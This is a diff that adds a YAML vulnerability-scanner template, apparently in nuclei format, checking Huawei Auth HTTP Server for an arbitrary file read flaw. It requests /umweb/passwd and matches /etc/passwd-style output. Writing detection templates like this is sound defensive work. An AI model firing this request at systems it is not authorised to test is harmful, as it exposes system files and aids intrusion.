@@ -1,0 +1,35 @@
+id: huawei-authhttp-lfi
+name: Huawei Auth Http Server - Arbitrary File Read
+author: DhiyaneshDk
+severity: high
+description: Huawei Auth HTTP Server is vulnerable to Arbitrary File Read.
+tags:
+- lfi
+- huawei
+- authhttp
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s?__biz=MzIxMTg1ODAwNw==&mid=2247498499&idx=1&sn=6850c3e9a3df795e48ba9a10c9772ddd
+- https://github.com/Vme18000yuan/FreePOC/blob/master/poc/pocsuite/huawei-auth-http-readfile.py
+info:
+  cwe-id: CWE-22
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /umweb/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    words:
+    - Huawei Auth-Http Server
+    case-insensitive: true
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
